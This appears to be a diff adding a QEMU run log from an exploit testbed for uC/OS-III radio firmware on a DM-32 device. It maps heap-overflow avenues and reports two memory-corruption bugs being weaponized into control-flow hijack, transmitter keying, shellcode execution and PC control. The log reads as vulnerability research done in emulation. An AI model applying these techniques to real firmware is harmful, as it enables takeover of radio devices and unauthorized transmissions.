@@ -1,0 +1,87 @@
+# uC/OS-III CK803S DM-32 exploit testbed -- qemu-system-cskyv2 -M dm32 end-to-end run
+# (csky-elf-gcc 14.3 build; 'timeout 10' kills QEMU -> make Error 124 is expected)
+
+timeout 10 qemu-system-cskyv2 -M dm32 -cpu ck803 -L pc-bios -display none -monitor none -serial stdio -kernel app.bin
+
+==== uC/OS-III CK803S  --  DM-32 EXPLOIT TESTBED ====
+
+---- stock segment BUMP allocator model (reversed from the stock) ----
+  -- seg init: magic=HEAP base=0x00011a58 cur=0x00011a58 free=0x00001000  (no inline block headers)
+  region_end=0x00012a58 &PCB=0x00012a58  (PCB immediately after region, as on the stock -> top-of-heap overflow reaches it)
+  alloc a=0x00011a58 b=0x00011a78 c=0x00011aa8
+  b-a=0x00000020 c-b=0x00000030  (== payload sizes: blocks are CONTIGUOUS, no inline headers)
+  -- seg after 3 allocs: magic=HEAP base=0x00011a58 cur=0x00011ab8 free=0x00000fa0  (no inline block headers)
+  Pool_RemSizeGet ok=0x00000001 free=0x00000fa0
+
+  -- sub-segments carved from the default heap (Mem_SegCreate) --
+  -- seg child1 (POOL, carved): magic=POOL base=0x00011ab8 cur=0x00011ab8 free=0x00000100  (no inline block headers)
+  -- seg child2 (POOL, carved): magic=POOL base=0x00011bb8 cur=0x00011bb8 free=0x00000100  (no inline block headers)
+    child1 region-info: addr=0x00011ab8 end=0x00011bb7 size=0x00000100  (end=addr+size-1 @desc +0x18/+0x1c/+0x28 -- BOOKKEEPING; the live alloc bound is free@0x44)
+    child2.base - child1.base = 0x00000100  (carved sequentially -> adjacent; a child overflow reaches the next child)
+    parent free after carving = 0x00000da0  (parent bump consumed both child regions)
+    alloc from child1 = 0x00011ab8  (bump within child1's carved region)
+    descriptor list (head->next, by base): 0x00011bb8 0x00011ab8 0x00011a58 
+    (SegClr/destroy splices a descriptor out via next/prev @+0x08/+0x0c)
+  -- seg after whole-segment clear: magic=NONE base=0x00000000 cur=0x00000000 free=0x00000000  (no inline block headers)
+  after clear: RemSizeGet ok=0x00000000  (NONE magic rejected)
+  magics: POOL=0x4c4f4f50 HEAP=0x50414548 NONE=0x454e4f4e
+  NOTE (exploitation surface): no inline metadata / free list -> no glibc unlink,
+  no per-block free (no UAF/double-free). The reachable avenues are:
+   1) mid-region overflow -> ADJACENT OBJECT's data (same segment).
+   2) cross-segment overflow -> the NEXT carved child region (adjacent segments).
+   3) top-of-segment overflow -> the PCB (cur/free) -> redirect the next alloc.
+   4) overflow landing on a descriptor -> corrupt cur/free/magic (redirect next alloc) or
+      next/prev (write-what-where via the SegClr splice). addr/end/size@0x18-0x28 are
+      bookkeeping, NOT consulted by the bump bounds (which use free@0x44).
+  All conditional/layout-dependent; none is a generic allocator primitive.
+---- heap self-test done ----
+
+---- OS_TCB layout (fidelity check vs stock NamePtr@+0x34) ----
+  sizeof(OS_TCB)   = 0x000000c4
+  offsetof StkPtr  = 0x00000000  (stock: 0x00)
+  offsetof NamePtr = 0x0000000c  (stock: 0x34)
+
+---- executable-RAM (no-NX) audit ----
+  stack stub returned 0x000000ab  (expect 0xAB -> stack is executable; CK803S nommu, no NX)
+
+OSInit...
+OSStart (cds data task + attacker)...
+[cds] data task up: pending on RX shim
+[svc] deferred-callback drain task up
+
+==== HARNESS: benign APRS record (len 40) ====
+  [APRS] classify: staged len=0x00000028 -> addAprsRecord (80-byte sink)
+  [APRS] addAprsRecord returned (no overflow this record)
+
+==== HARNESS: bug#2 DMR reassembler -- 37 fragments (burst 10, fragsize 22) ====
+  g_cds_reasm.counter after the march = 0xdeadbf05
+  -> ~0xdeadbeef+22 means the counter SELF-HIJACKED: the next write targets
+     buffer+counter = an ARBITRARY WRITE (bug#2 write-what-where, proven non-fatally).
+
+==== HARNESS: bug#2 WEAPONIZED -- arbitrary write -> deferred-callback fn-ptr ====
+  bug#2 arb-write: &Pwned2=0x03001494 -> g_defcb.slot[0].fn@0x0003e174
+
+########## PWNED2: bug#2 control-flow hijack ##########
+  bug#2 arbitrary write set the deferred-callback fn-ptr -> the drain task called Pwned2.
+  arg=0x0000c0de  -- keying TX:
+  [TX-SHIM] *** TX KEYED *** slot=0x00000002 (exploit reached the transmitter; captured, NOT emitted)
+######################################################
+
+==== HARNESS: bug#2 -> ret2SHELLCODE (inject + execute code, no-NX) ====
+  planted 0x00000006 bytes of CK803 payload at 0x00010018
+  g_sc_mark after drain = 0x0000005c  -> INJECTED SHELLCODE EXECUTED (full arbitrary code exec via bug#2 + no-NX)
+
+==== HARNESS: bug#1 addAprsRecord -- oversized ramp record -> crash oracle ====
+  record[i]=i; the saved r15 becomes the bytes at its offset; oracle prints EPC.
+  [APRS] classify: staged len=0x000000a0 -> addAprsRecord (80-byte sink)
+
+########## CPU FAULT (crash-capture oracle) ##########
+  vec=0x00000002  (1=misalign 2=access 3=divz 4=illegal 5=priv)
+  EPC=0x77767574  <- faulting PC = the value that landed on the saved return address
+  EPSR=0x80020140
+  If EPC matches the injected overflow bytes, the exploit CONTROLS PC.
+  (stock behavior from here: br . spin, interrupts off -> the hard lock.)
+######################################################
+qemu-system-cskyv2: terminating on signal 15 from pid 46153 (<unknown process>)
+dm32-events: unimp=0 unassigned=1 flash_store=0 dac_pd=0 lcd_mux=0 lcd_off=0 ssi_discard=0 nor_wel=0 adc_pad=0 wdt_locked=0 pad_conflict=0 pad_unclaimed=0 i2c_nak=0
+make: *** [run] Error 124
